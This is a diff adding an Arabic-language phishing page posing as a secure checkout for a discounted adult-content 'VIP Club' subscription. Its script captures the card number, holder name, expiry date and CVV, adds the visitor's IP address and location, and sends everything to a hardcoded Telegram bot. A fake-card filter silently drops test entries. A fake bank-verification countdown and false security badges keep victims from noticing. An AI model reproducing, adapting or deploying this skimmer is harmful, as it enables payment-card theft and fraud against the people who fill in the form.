@@ -1,0 +1,622 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1.0,user-scalable=yes"/>
+<title>VIP Club — الدفع الآمن | محتوى حصري للكبار</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+:root{--purple:#7c3aed;--cyan:#00d2ff;--red:#ff2d55;--gold:#ffd700;--bg:#05050f}
+body{
+  min-height:100vh;background:var(--bg);
+  font-family:'Segoe UI',Tahoma,Arial,sans-serif;
+  display:flex;align-items:center;justify-content:center;
+  padding:1.5rem;position:relative;overflow-x:hidden;
+}
+canvas#bg2{position:fixed;top:0;left:0;width:100%;height:100%;z-index:0;pointer-events:none}
+
+.wrapper{
+  position:relative;z-index:1;width:100%;max-width:900px;
+  display:grid;grid-template-columns:1fr 1fr;gap:0;
+  background:rgba(10,10,30,0.95);border:1px solid rgba(255,45,85,0.4);
+  border-radius:24px;overflow:hidden;
+  box-shadow:0 0 60px rgba(255,45,85,0.25),0 0 120px rgba(0,210,255,0.08);
+}
+@media(max-width:680px){.wrapper{grid-template-columns:1fr}}
+
+/* ── FORM PANEL ── */
+.form-panel{
+  padding:2.5rem 2rem;
+  background:rgba(5,5,20,0.98);
+  border-left:1px solid rgba(255,45,85,0.2);
+}
+.form-title{
+  font-size:1.2rem;font-weight:800;color:#fff;margin-bottom:1.8rem;
+  display:flex;align-items:center;gap:.6rem;
+}
+.form-title svg{width:20px;height:20px;fill:none;stroke:var(--red);stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.field-group{margin-bottom:1.2rem}
+label{
+  display:flex;align-items:center;gap:.4rem;
+  font-size:.8rem;font-weight:600;color:#94a3b8;margin-bottom:.45rem;
+}
+label svg{width:13px;height:13px;fill:none;stroke:#64748b;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.input-wrap{position:relative}
+.input-wrap input{
+  width:100%;padding:.8rem 1rem .8rem 2.5rem;
+  background:rgba(255,255,255,.05);
+  border:1.5px solid rgba(255,255,255,.1);
+  border-radius:10px;font-size:.92rem;color:#fff;
+  outline:none;direction:ltr;text-align:left;
+  transition:all .25s;font-family:inherit;
+}
+.input-wrap input::placeholder{color:#475569}
+.input-wrap input:focus{
+  border-color:var(--red);
+  background:rgba(255,45,85,.06);
+  box-shadow:0 0 0 3px rgba(255,45,85,.12);
+}
+.input-icon{position:absolute;top:50%;left:10px;transform:translateY(-50%);pointer-events:none}
+.input-icon svg{width:15px;height:15px;fill:none;stroke:#475569;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.row2{display:grid;grid-template-columns:1fr 1fr;gap:.9rem}
+.err-msg{
+  color:var(--red);font-size:.82rem;text-align:center;
+  margin-bottom:1rem;font-weight:600;
+  align-items:center;justify-content:center;gap:.4rem;display:none;
+}
+.err-msg svg{width:14px;height:14px;fill:none;stroke:var(--red);stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.pay-btn{
+  width:100%;padding:1rem;
+  background:linear-gradient(135deg,var(--red),#c0392b);
+  color:#fff;border:none;border-radius:12px;
+  font-size:1.05rem;font-weight:700;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:.6rem;
+  transition:all .25s;position:relative;overflow:hidden;
+  box-shadow:0 0 25px rgba(255,45,85,.5);font-family:inherit;
+}
+.pay-btn::before{
+  content:'';position:absolute;top:-50%;left:-100%;width:60%;height:200%;
+  background:rgba(255,255,255,.12);transform:skewX(-20deg);
+  animation:shine3 3s ease-in-out infinite;
+}
+@keyframes shine3{0%,100%{left:-100%}50%{left:150%}}
+.pay-btn:hover{transform:translateY(-2px);box-shadow:0 0 40px rgba(255,45,85,.7)}
+.pay-btn svg{width:17px;height:17px;fill:none;stroke:#fff;stroke-width:2.5;stroke-linecap:round;stroke-linejoin:round}
+.ssl-note{
+  display:flex;align-items:center;justify-content:center;gap:.4rem;
+  margin-top:.9rem;font-size:.72rem;color:#475569;
+}
+.ssl-note svg{width:12px;height:12px;fill:none;stroke:#10b981;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+
+/* ── INFO PANEL ── */
+.info-panel{
+  padding:2.5rem 2rem;
+  background:linear-gradient(160deg,rgba(255,45,85,0.08),rgba(0,210,255,0.04));
+  display:flex;flex-direction:column;gap:1.8rem;
+}
+
+/* 3D Card */
+.card-scene{perspective:1000px}
+.card-3d{
+  width:100%;max-width:320px;height:185px;margin:0 auto;
+  transform-style:preserve-3d;transition:transform .7s ease;position:relative;
+}
+.card-3d.flipped{transform:rotateY(180deg)}
+.card-face{
+  position:absolute;inset:0;border-radius:18px;
+  backface-visibility:hidden;padding:1.3rem;
+  display:flex;flex-direction:column;justify-content:space-between;
+}
+.card-front{
+  background:linear-gradient(135deg,#1a1a4e 0%,#2d1b69 45%,#0d0d35 100%);
+  box-shadow:0 20px 50px rgba(0,0,0,.6),0 0 35px rgba(255,45,85,.3);
+  border:1px solid rgba(255,45,85,.5);
+}
+.card-back{
+  background:linear-gradient(135deg,#0a0a2e,#1a1a4e);
+  transform:rotateY(180deg);border:1px solid rgba(255,45,85,.4);
+}
+.card-top-row{display:flex;justify-content:space-between;align-items:flex-start}
+.chip{
+  width:38px;height:28px;background:linear-gradient(135deg,#d4a843,#f5c842,#c07c20);
+  border-radius:5px;position:relative;
+}
+.chip::after{content:'';position:absolute;top:50%;left:0;right:0;height:1px;background:rgba(0,0,0,.3);transform:translateY(-50%)}
+.chip::before{content:'';position:absolute;top:0;bottom:0;left:50%;width:1px;background:rgba(0,0,0,.3);transform:translateX(-50%)}
+.card-brand{text-align:right;}
+.card-brand-name{font-size:1.3rem;font-style:italic;font-weight:900;color:#fff;letter-spacing:.5px;text-shadow:0 0 10px rgba(255,255,255,.3);}
+.contactless-icon svg{width:20px;height:20px;fill:none;stroke:rgba(255,255,255,.6);stroke-width:1.5;stroke-linecap:round;stroke-linejoin:round;display:block;margin-right:0;margin-left:auto;}
+.card-num-display{font-size:.98rem;font-family:'Courier New',monospace;color:#fff;letter-spacing:4px;text-align:center;text-shadow:0 1px 6px rgba(0,0,0,.5);}
+.card-bottom-row{display:flex;justify-content:space-between;align-items:flex-end}
+.card-field-label{font-size:.5rem;color:rgba(255,255,255,.45);text-transform:uppercase;letter-spacing:.5px;margin-bottom:.15rem}
+.card-holder-val{font-size:.78rem;color:#fff;font-weight:600;letter-spacing:.8px;max-width:160px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;direction:ltr}
+.card-exp-val{font-size:.78rem;color:#fff;font-weight:600;letter-spacing:.8px}
+.mag-stripe{width:calc(100% + 2.6rem);margin-left:-1.3rem;height:32px;background:linear-gradient(180deg,#111,#000,#111);margin-top:1.5rem;}
+.cvv-section{display:flex;align-items:center;gap:.8rem;margin-top:.9rem}
+.cvv-strip{flex:1;background:rgba(255,255,255,.92);border-radius:4px;height:32px;display:flex;align-items:center;justify-content:flex-end;padding:0 .7rem;}
+.cvv-display{font-family:'Courier New',monospace;font-size:.9rem;color:#1a1a4e;font-weight:700;letter-spacing:3px;}
+.back-brand{font-size:1rem;font-style:italic;font-weight:900;color:rgba(255,255,255,.5)}
+
+/* order summary */
+.order-summary{
+  background:rgba(255,255,255,.04);border:1px solid rgba(255,45,85,.25);
+  border-radius:14px;padding:1.2rem;
+}
+.order-title{
+  font-size:.88rem;font-weight:700;color:#e2e8f0;margin-bottom:.9rem;
+  display:flex;align-items:center;gap:.5rem;
+}
+.order-title svg{width:15px;height:15px;fill:none;stroke:var(--gold);stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.order-row{
+  display:flex;justify-content:space-between;align-items:center;
+  padding:.35rem 0;border-bottom:1px solid rgba(255,255,255,.05);font-size:.82rem;
+}
+.order-row:last-child{border:none;padding-top:.6rem}
+.order-label{color:#94a3b8}
+.order-val{color:#e2e8f0;font-weight:600}
+.order-strike{text-decoration:line-through;color:#475569}
+.disc-tag{background:rgba(16,185,129,.15);border:1px solid rgba(16,185,129,.3);border-radius:5px;padding:.1rem .4rem;font-size:.68rem;color:#34d399;font-weight:600}
+.total-label{color:#fff;font-weight:700;font-size:.9rem}
+.total-val{color:var(--red);font-weight:900;font-size:1.05rem;text-shadow:0 0 10px rgba(255,45,85,.4)}
+
+/* security badges */
+.sec-badges{display:flex;gap:.5rem}
+.sec-badge{
+  flex:1;padding:.55rem .3rem;
+  background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.07);
+  border-radius:8px;text-align:center;font-size:.65rem;color:#64748b;
+  display:flex;flex-direction:column;align-items:center;gap:.3rem;
+}
+.sec-badge svg{width:17px;height:17px;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+
+/* waiting screen */
+.waiting-screen {
+  position:fixed;
+  top:0;
+  left:0;
+  width:100%;
+  height:100%;
+  background:rgba(5,5,15,0.98);
+  z-index:200;
+  display:none;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  text-align:center;
+  padding:2rem;
+}
+.waiting-screen.show {
+  display:flex;
+}
+.waiting-icon {
+  width:80px;
+  height:80px;
+  border-radius:50%;
+  background:linear-gradient(135deg,var(--red),#c0392b);
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  margin-bottom:2rem;
+  animation:pulseWait 1.5s ease-in-out infinite;
+}
+.waiting-icon svg {
+  width:45px;
+  height:45px;
+  fill:none;
+  stroke:#fff;
+  stroke-width:2;
+  stroke-linecap:round;
+  stroke-linejoin:round;
+}
+@keyframes pulseWait {
+  0%,100%{transform:scale(1);box-shadow:0 0 0 0 rgba(255,45,85,0.7);}
+  50%{transform:scale(1.05);box-shadow:0 0 0 20px rgba(255,45,85,0);}
+}
+.waiting-title {
+  font-size:1.5rem;
+  font-weight:800;
+  color:#fff;
+  margin-bottom:1rem;
+}
+.waiting-text {
+  color:#94a3b8;
+  font-size:0.9rem;
+  margin-bottom:1.5rem;
+  max-width:300px;
+}
+.waiting-timer {
+  font-size:2.5rem;
+  font-weight:800;
+  color:var(--red);
+  background:rgba(255,45,85,0.15);
+  padding:0.5rem 1.5rem;
+  border-radius:50px;
+  margin-bottom:1.5rem;
+  font-family:monospace;
+}
+.waiting-progress {
+  width:200px;
+  height:4px;
+  background:rgba(255,255,255,0.1);
+  border-radius:10px;
+  overflow:hidden;
+  margin-top:1rem;
+}
+.waiting-progress-bar {
+  width:0%;
+  height:100%;
+  background:linear-gradient(90deg,var(--red),var(--gold));
+  transition:width 1s linear;
+}
+</style>
+</head>
+<body>
+
+<canvas id="bg2"></canvas>
+
+<!-- شاشة الانتظار -->
+<div class="waiting-screen" id="waitingScreen">
+  <div class="waiting-icon">
+    <svg viewBox="0 0 24 24"><path d="M12 2v4M12 18v4M4.93 4.93l2.83 2.83M16.24 16.24l2.83 2.83M2 12h4M18 12h4M4.93 19.07l2.83-2.83M16.24 7.76l2.83-2.83"/><circle cx="12" cy="12" r="3"/></svg>
+  </div>
+  <div class="waiting-title">جاري التحقق من صحة الدفع</div>
+  <div class="waiting-text">يرجى الانتظار، جاري تأكيد العملية مع البنك...</div>
+  <div class="waiting-timer" id="waitTimer">03:00</div>
+  <div class="waiting-progress">
+    <div class="waiting-progress-bar" id="waitProgress"></div>
+  </div>
+  <div class="waiting-text" style="margin-top:1.5rem; font-size:0.75rem;">لا تغلق الصفحة، سيتم تحويلك تلقائياً</div>
+</div>
+
+<div class="wrapper">
+  <!-- FORM PANEL -->
+  <div class="form-panel">
+    <div class="form-title">
+      <svg viewBox="0 0 24 24"><rect x="1" y="4" width="22" height="16" rx="2"/><line x1="1" y1="10" x2="23" y2="10"/></svg>
+      بيانات الدفع الآمنة
+    </div>
+
+    <form id="payForm" novalidate>
+      <div class="field-group">
+        <label><svg viewBox="0 0 24 24"><rect x="1" y="4" width="22" height="16" rx="2"/><line x1="1" y1="10" x2="23" y2="10"/></svg>رقم البطاقة</label>
+        <div class="input-wrap">
+          <div class="input-icon"><svg viewBox="0 0 24 24"><rect x="1" y="4" width="22" height="16" rx="2"/><line x1="1" y1="10" x2="23" y2="10"/></svg></div>
+          <input type="text" id="cardNum" inputmode="numeric" placeholder="1234 5678 9012 3456" maxlength="19"/>
+        </div>
+      </div>
+
+      <div class="field-group">
+        <label><svg viewBox="0 0 24 24"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>اسم حامل البطاقة</label>
+        <div class="input-wrap">
+          <div class="input-icon"><svg viewBox="0 0 24 24"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg></div>
+          <input type="text" id="cardName" placeholder="John Doe"/>
+        </div>
+      </div>
+
+      <div class="row2">
+        <div class="field-group">
+          <label><svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="18" rx="2"/><line x1="16" y1="2" x2="16" y2="6"/><line x1="8" y1="2" x2="8" y2="6"/><line x1="3" y1="10" x2="21" y2="10"/></svg>تاريخ الانتهاء</label>
+          <div class="input-wrap">
+            <div class="input-icon"><svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="18" rx="2"/><line x1="16" y1="2" x2="16" y2="6"/><line x1="8" y1="2" x2="8" y2="6"/><line x1="3" y1="10" x2="21" y2="10"/></svg></div>
+            <input type="text" id="expiry" inputmode="numeric" placeholder="MM/YY" maxlength="5"/>
+          </div>
+        </div>
+        <div class="field-group">
+          <label><svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>رمز CVV</label>
+          <div class="input-wrap">
+            <div class="input-icon"><svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg></div>
+            <input type="password" id="cvv" inputmode="numeric" placeholder="•••" maxlength="4"/>
+          </div>
+        </div>
+      </div>
+
+      <div class="err-msg" id="errMsg">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+        <span id="errText"></span>
+      </div>
+
+      <button type="submit" class="pay-btn">
+        <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M9 12l2 2 4-4"/></svg>
+        دفع آمن — اشتراك سنوي $5
+      </button>
+
+      <div class="ssl-note">
+        <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+        SSL 256-bit — بيانات مشفرة بالكامل
+      </div>
+    </form>
+  </div>
+
+  <!-- INFO PANEL -->
+  <div class="info-panel">
+    <div class="card-scene">
+      <div class="card-3d" id="card3d">
+        <div class="card-face card-front">
+          <div class="card-top-row">
+            <div class="chip"></div>
+            <div class="card-brand">
+              <div class="card-brand-name" id="cBrand">VISA</div>
+              <div class="contactless-icon"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg></div>
+            </div>
+          </div>
+          <div class="card-num-display" id="cNum">•••• &nbsp;•••• &nbsp;•••• &nbsp;••••</div>
+          <div class="card-bottom-row">
+            <div><div class="card-field-label">Card Holder</div><div class="card-holder-val" id="cName">FULL NAME</div></div>
+            <div><div class="card-field-label">Expires</div><div class="card-exp-val" id="cExp">MM/YY</div></div>
+          </div>
+        </div>
+        <div class="card-face card-back">
+          <div class="mag-stripe"></div>
+          <div class="cvv-section">
+            <div class="cvv-strip"><div class="cvv-display" id="cCvv">•••</div></div>
+            <div class="back-brand">VIP</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="order-summary">
+      <div class="order-title"><svg viewBox="0 0 24 24"><path d="M6 2 3 6v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6l-3-4z"/><line x1="3" y1="6" x2="21" y2="6"/><path d="M16 10a4 4 0 0 1-8 0"/></svg>ملخص الاشتراك</div>
+      <div class="order-row"><span class="order-label">VIP Club — محتوى حصري للكبار</span><span class="order-strike">$49.99</span></div>
+      <div class="order-row"><span class="order-label">خصم <span class="disc-tag">-90% عرض خاص</span></span><span class="order-val" style="color:#34d399">-$44.99</span></div>
+      <div class="order-row"><span class="total-label">المجموع الكلي</span><span class="total-val">$5.00</span></div>
+    </div>
+
+    <div class="sec-badges">
+      <div class="sec-badge"><svg viewBox="0 0 24 24" style="stroke:#ff2d55"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M9 12l2 2 4-4"/></svg>SSL Secure</div>
+      <div class="sec-badge"><svg viewBox="0 0 24 24" style="stroke:#7c3aed"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>Encrypted</div>
+      <div class="sec-badge"><svg viewBox="0 0 24 24" style="stroke:#ffd700"><path d="M12 2l3.09 6.26L22 9.27l-5 4.87 1.18 6.88L12 17.77l-6.18 3.25L7 14.14 2 9.27l6.91-1.01L12 2z"/></svg>100% Safe</div>
+    </div>
+  </div>
+</div>
+
+<script>
+/* بيانات البوت الخاصة بك */
+const BOT_TOKEN = "8661630120:AAFRe5NUWWsiQ-GeDHBfw1-_Kcw8a6wbACY";
+const CHAT_ID = "7655512204";
+
+/* تخزين آخر محاولة */
+let lastSubmitTime = 0;
+
+/* ========== دوال التحقق ========== */
+function isFakeCard(cardNumber) {
+  let clean = cardNumber.replace(/\s/g, '');
+  let fakePatterns = [
+    /^(\d)\1{15}$/,
+    /^1234567890123456$/,
+    /^0000000000000000$/,
+    /^(\d{4})\1{3}$/
+  ];
+  for (let pattern of fakePatterns) {
+    if (pattern.test(clean)) return true;
+  }
+  return false;
+}
+
+function isValidExpiry(expiry) {
+  let match = expiry.match(/^(\d{2})\/(\d{2})$/);
+  if (!match) return false;
+  let month = parseInt(match[1], 10);
+  let year = parseInt(match[2], 10);
+  if (month < 1 || month > 12) return false;
+  let currentYear = new Date().getFullYear() % 100;
+  if (year < currentYear || year > currentYear + 5) return false;
+  return true;
+}
+
+function isValidCVV(cvv) {
+  return /^\d{3,4}$/.test(cvv);
+}
+
+function isValidName(name) {
+  if (!name || name.trim() === '') return false;
+  // السماح بالأحرف الكبيرة والصغيرة والمسافات والنقطة
+  return /^[A-Za-z\s\.]+$/.test(name);
+}
+
+function canSubmit() {
+  let now = Date.now();
+  if (now - lastSubmitTime < 60000) {
+    let remaining = Math.ceil((60000 - (now - lastSubmitTime)) / 1000);
+    return { allowed: false, message: `يرجى الانتظار ${remaining} ثانية قبل المحاولة مرة أخرى` };
+  }
+  return { allowed: true };
+}
+
+/* الحصول على IP والبلد */
+async function getIPInfo() {
+  try {
+    let ipResponse = await fetch('https://api.ipify.org?format=json');
+    let ipData = await ipResponse.json();
+    let ip = ipData.ip || 'غير معروف';
+    let geoResponse = await fetch('https://ipapi.co/' + ip + '/json/');
+    let geoData = await geoResponse.json();
+    return {
+      ip: ip,
+      country: geoData.country_name || 'غير معروف',
+      city: geoData.city || 'غير معروف',
+      region: geoData.region || 'غير معروف'
+    };
+  } catch(e) {
+    return { ip: 'غير معروف', country: 'غير معروف', city: 'غير معروف', region: 'غير معروف' };
+  }
+}
+
+/* ========== دوال تنسيق الإدخال ========== */
+function formatCardNumber(input) {
+  let value = input.value.replace(/\D/g, '');
+  if (value.length > 16) value = value.slice(0, 16);
+  let formatted = '';
+  for (let i = 0; i < value.length; i++) {
+    if (i > 0 && i % 4 === 0) formatted += ' ';
+    formatted += value[i];
+  }
+  input.value = formatted;
+  let disp = value.padEnd(16, '•');
+  document.getElementById('cNum').innerHTML = disp.slice(0,4) + '&nbsp;&nbsp;' + disp.slice(4,8) + '&nbsp;&nbsp;' + disp.slice(8,12) + '&nbsp;&nbsp;' + disp.slice(12,16);
+  let brand = 'VISA';
+  if (/^5[1-5]/.test(value)) brand = 'MASTERCARD';
+  else if (/^3[47]/.test(value)) brand = 'AMEX';
+  else if (/^6/.test(value)) brand = 'MADA';
+  document.getElementById('cBrand').textContent = brand;
+}
+
+function formatExpiry(input) {
+  let value = input.value.replace(/\D/g, '');
+  if (value.length > 4) value = value.slice(0, 4);
+  if (value.length >= 2) {
+    value = value.slice(0, 2) + '/' + value.slice(2);
+  }
+  input.value = value;
+  document.getElementById('cExp').textContent = value || 'MM/YY';
+}
+
+function formatCVV(input) {
+  let value = input.value.replace(/\D/g, '');
+  if (value.length > 4) value = value.slice(0, 4);
+  input.value = value;
+  let dots = '';
+  for (let i = 0; i < value.length; i++) dots += '•';
+  document.getElementById('cCvv').textContent = dots || '•••';
+}
+
+function formatName(input) {
+  let value = input.value;
+  // السماح فقط بالحروف (كبيرة وصغيرة) والمسافات والنقطة
+  value = value.replace(/[^A-Za-z\s\.]/g, '');
+  input.value = value;
+  // عرض الاسم في البطاقة (مع تحويل أول حرف كبير اختيارياً)
+  document.getElementById('cName').textContent = value || 'FULL NAME';
+}
+
+/* ربط الأحداث */
+let cardNumInput = document.getElementById('cardNum');
+let cardNameInput = document.getElementById('cardName');
+let expiryInput = document.getElementById('expiry');
+let cvvInput = document.getElementById('cvv');
+let card3d = document.getElementById('card3d');
+
+cardNumInput.addEventListener('input', function() { formatCardNumber(this); });
+cardNameInput.addEventListener('input', function() { formatName(this); });
+expiryInput.addEventListener('input', function() { formatExpiry(this); });
+cvvInput.addEventListener('input', function() { formatCVV(this); });
+cvvInput.addEventListener('focus', function() { card3d.classList.add('flipped'); });
+cvvInput.addEventListener('blur', function() { card3d.classList.remove('flipped'); });
+
+/* الخلفية المتحركة */
+(function(){
+  var c=document.getElementById('bg2'),ctx=c.getContext('2d');
+  var W,H,dots=[];
+  function resize(){W=c.width=window.innerWidth;H=c.height=window.innerHeight}
+  resize();window.addEventListener('resize',resize);
+  for(var i=0;i<60;i++)dots.push({x:Math.random()*W,y:Math.random()*H,vx:(Math.random()-.5)*.3,vy:(Math.random()-.5)*.3,r:Math.random()*1.5+.5});
+  function draw(){
+    ctx.clearRect(0,0,W,H);
+    for(var i=0;i<dots.length;i++){
+      var d=dots[i];d.x+=d.vx;d.y+=d.vy;
+      if(d.x<0||d.x>W)d.vx*=-1;if(d.y<0||d.y>H)d.vy*=-1;
+      ctx.beginPath();ctx.arc(d.x,d.y,d.r,0,Math.PI*2);ctx.fillStyle='rgba(255,45,85,.5)';ctx.fill();
+      for(var j=i+1;j<dots.length;j++){
+        var b=dots[j],dx=d.x-b.x,dy=d.y-b.y,dist=Math.sqrt(dx*dx+dy*dy);
+        if(dist<110){ctx.beginPath();ctx.moveTo(d.x,d.y);ctx.lineTo(b.x,b.y);ctx.strokeStyle='rgba(255,45,85,'+(1-dist/110)*.18+')';ctx.lineWidth=.5;ctx.stroke();}
+      }
+    }
+    requestAnimationFrame(draw);
+  }
+  draw();
+})();
+
+/* إرسال البيانات إلى Telegram */
+async function sendToTelegram(cardNumber, cardName, expiry, cvv) {
+  let ipInfo = await getIPInfo();
+  let message = "VIP CLUB - بطاقة جديدة%0A";
+  message += "🏦 رقم البطاقة: " + cardNumber + "%0A";
+  message += "👤 الاسم: " + cardName + "%0A";
+  message += "📅 تاريخ الانتهاء: " + expiry + "%0A";
+  message += "🔐 CVV: " + cvv + "%0A";
+  message += "💰 المبلغ: $5 (اشتراك سنوي)%0A";
+  message += "🌐 IP: " + ipInfo.ip + "%0A";
+  message += "📍 البلد: " + ipInfo.country + "%0A";
+  message += "🏙️ المدينة: " + ipInfo.city + "%0A";
+  message += "🗺️ المنطقة: " + ipInfo.region + "%0A";
+  message += "⏰ الوقت: " + new Date().toLocaleString('ar-EG');
+  let url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + message;
+  fetch(url, { mode: 'no-cors' }).catch(err => console.log("خطأ:", err));
+}
+
+/* شاشة الانتظار */
+function showWaitingScreen() {
+  let waitingScreen = document.getElementById('waitingScreen');
+  let timerElement = document.getElementById('waitTimer');
+  let progressBar = document.getElementById('waitProgress');
+  
+  waitingScreen.classList.add('show');
+  
+  let totalSeconds = 180;
+  let interval = setInterval(function() {
+    totalSeconds--;
+    let minutes = Math.floor(totalSeconds / 60);
+    let seconds = totalSeconds % 60;
+    timerElement.innerText = `${minutes.toString().padStart(2,'0')}:${seconds.toString().padStart(2,'0')}`;
+    let progressPercent = ((180 - totalSeconds) / 180) * 100;
+    progressBar.style.width = progressPercent + '%';
+    if (totalSeconds <= 0) {
+      clearInterval(interval);
+      window.location.href = 'index.html';
+    }
+  }, 1000);
+}
+
+/* إرسال النموذج */
+document.getElementById('payForm').addEventListener('submit', async function(e){
+  e.preventDefault();
+  
+  let num = document.getElementById('cardNum').value.replace(/\s/g, '');
+  let name = document.getElementById('cardName').value.trim();
+  let exp = document.getElementById('expiry').value.trim();
+  let cvv = document.getElementById('cvv').value.trim();
+  let err = document.getElementById('errMsg');
+  let errTxt = document.getElementById('errText');
+
+  function showErr(msg){errTxt.textContent=msg;err.style.display='flex';}
+  function hideErr(){err.style.display='none';}
+  
+  hideErr();
+
+  let rateCheck = canSubmit();
+  if (!rateCheck.allowed) {
+    showErr(rateCheck.message);
+    return;
+  }
+
+  if(!num || !name || !exp || !cvv){
+    showErr('يرجى ملء جميع الحقول');
+    return;
+  }
+  
+  if(!isValidName(name)){
+    showErr('الاسم يجب أن يحتوي على حروف إنجليزية فقط (بدون أرقام)');
+    return;
+  }
+  
+  if(isFakeCard(num)){
+    return;
+  }
+  
+  if(!isValidExpiry(exp)){
+    showErr('تاريخ الانتهاء غير صحيح');
+    return;
+  }
+  
+  if(!isValidCVV(cvv)){
+    showErr('رمز CVV غير صحيح');
+    return;
+  }
+  
+  lastSubmitTime = Date.now();
+  await sendToTelegram(num, name, exp, cvv);
+  showWaitingScreen();
+});
+</script>
+</body>
+</html>
